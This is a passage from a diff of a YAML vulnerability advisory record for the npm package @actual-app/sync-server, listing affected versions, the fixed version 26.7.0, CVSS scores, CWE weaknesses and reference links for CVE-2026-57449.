+      - pkg:npm/%40actual-app/sync-server@26.4.0-nightly.20260402
+      - pkg:npm/%40actual-app/sync-server@26.4.0-nightly.20260403
+      - pkg:npm/%40actual-app/sync-server@26.4.0-nightly.20260404
+      - pkg:npm/%40actual-app/sync-server@26.4.0-nightly.20260405
+      - pkg:npm/%40actual-app/sync-server@26.4.0
+      - pkg:npm/%40actual-app/sync-server@26.5.0-nightly.20260406
+      - pkg:npm/%40actual-app/sync-server@26.5.0-nightly.20260407
+      - pkg:npm/%40actual-app/sync-server@26.5.0-nightly.20260408
+      - pkg:npm/%40actual-app/sync-server@26.5.0-nightly.20260409
+      - pkg:npm/%40actual-app/sync-server@26.5.0-nightly.20260410
+      - pkg:npm/%40actual-app/sync-server@26.5.0-nightly.20260411
+      - pkg:npm/%40actual-app/sync-server@26.5.0-nightly.20260412
+      - pkg:npm/%40actual-app/sync-server@26.5.0-nightly.20260413
+      - pkg:npm/%40actual-app/sync-server@26.5.0-nightly.20260414
+      - pkg:npm/%40actual-app/sync-server@26.5.0-nightly.20260415
+      - pkg:npm/%40actual-app/sync-server@26.5.0-nightly.20260416
+      - pkg:npm/%40actual-app/sync-server@26.5.0-nightly.20260417
+      - pkg:npm/%40actual-app/sync-server@26.5.0-nightly.20260418
+      - pkg:npm/%40actual-app/sync-server@26.5.0-nightly.20260421
+      - pkg:npm/%40actual-app/sync-server@26.5.0-nightly.20260422
+      - pkg:npm/%40actual-app/sync-server@26.5.0-nightly.20260423
+      - pkg:npm/%40actual-app/sync-server@26.5.0-nightly.20260424
+      - pkg:npm/%40actual-app/sync-server@26.5.0-nightly.20260425
+      - pkg:npm/%40actual-app/sync-server@26.5.0-nightly.20260426
+      - pkg:npm/%40actual-app/sync-server@26.5.0-nightly.20260427
+      - pkg:npm/%40actual-app/sync-server@26.5.0-nightly.20260428
+      - pkg:npm/%40actual-app/sync-server@26.5.0-nightly.20260429
+      - pkg:npm/%40actual-app/sync-server@26.5.0-nightly.20260430
+      - pkg:npm/%40actual-app/sync-server@26.5.0-nightly.20260501
+      - pkg:npm/%40actual-app/sync-server@26.5.0-nightly.20260502
+      - pkg:npm/%40actual-app/sync-server@26.5.0-nightly.20260503
+      - pkg:npm/%40actual-app/sync-server@26.5.0
+      - pkg:npm/%40actual-app/sync-server@26.5.1
+      - pkg:npm/%40actual-app/sync-server@26.5.2
+      - pkg:npm/%40actual-app/sync-server@26.6.0-nightly.20260504
+      - pkg:npm/%40actual-app/sync-server@26.6.0-nightly.20260505
+      - pkg:npm/%40actual-app/sync-server@26.6.0-nightly.20260506
+      - pkg:npm/%40actual-app/sync-server@26.6.0-nightly.20260507
+      - pkg:npm/%40actual-app/sync-server@26.6.0-nightly.20260509
+      - pkg:npm/%40actual-app/sync-server@26.6.0-nightly.20260510
+      - pkg:npm/%40actual-app/sync-server@26.6.0-nightly.20260511
+      - pkg:npm/%40actual-app/sync-server@26.6.0-nightly.20260512
+      - pkg:npm/%40actual-app/sync-server@26.6.0-nightly.20260513
+      - pkg:npm/%40actual-app/sync-server@26.6.0-nightly.20260514
+      - pkg:npm/%40actual-app/sync-server@26.6.0-nightly.20260515
+      - pkg:npm/%40actual-app/sync-server@26.6.0-nightly.20260516
+      - pkg:npm/%40actual-app/sync-server@26.6.0-nightly.20260517
+      - pkg:npm/%40actual-app/sync-server@26.6.0-nightly.20260518
+      - pkg:npm/%40actual-app/sync-server@26.6.0-nightly.20260519
+      - pkg:npm/%40actual-app/sync-server@26.6.0-nightly.20260521
+      - pkg:npm/%40actual-app/sync-server@26.6.0-nightly.20260522
+      - pkg:npm/%40actual-app/sync-server@26.6.0-nightly.20260523
+      - pkg:npm/%40actual-app/sync-server@26.6.0-nightly.20260524
+      - pkg:npm/%40actual-app/sync-server@26.6.0-nightly.20260525
+      - pkg:npm/%40actual-app/sync-server@26.6.0-nightly.20260526
+      - pkg:npm/%40actual-app/sync-server@26.6.0-nightly.20260527
+      - pkg:npm/%40actual-app/sync-server@26.6.0-nightly.20260528
+      - pkg:npm/%40actual-app/sync-server@26.6.0-nightly.20260529
+      - pkg:npm/%40actual-app/sync-server@26.6.0-nightly.20260530
+      - pkg:npm/%40actual-app/sync-server@26.6.0-nightly.20260531
+      - pkg:npm/%40actual-app/sync-server@26.6.0-nightly.20260601
+      - pkg:npm/%40actual-app/sync-server@26.6.0
+    fixed_packages:
+      - pkg:npm/%40actual-app/sync-server@26.7.0
+    fixed_in_commits: []
+    introduced_in_commits: []
+severities:
+  - score: '7.1'
+    scoring_system: cvssv4
+    scoring_elements: CVSS:4.0/AV:N/AC:L/AT:N/PR:L/UI:N/VC:H/VI:N/VA:N/SC:N/SI:N/SA:N
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-m62c-5q34-f3cf/GHSA-m62c-5q34-f3cf.json
+  - score: HIGH
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-200
+  - CWE-284
+  - CWE-863
+references:
+  - url: https://github.com/actualbudget/actual
+    reference_type:
+    reference_id:
+  - url: https://github.com/actualbudget/actual/security/advisories/GHSA-m62c-5q34-f3cf
+    reference_type:
+    reference_id:
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-57449
+    reference_type:
+    reference_id: CVE-2026-57449
+exploits: []
+status: Published
+date_published: '2026-10-07 14:00:45+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '6.4'
+  risk_score: '3.2'
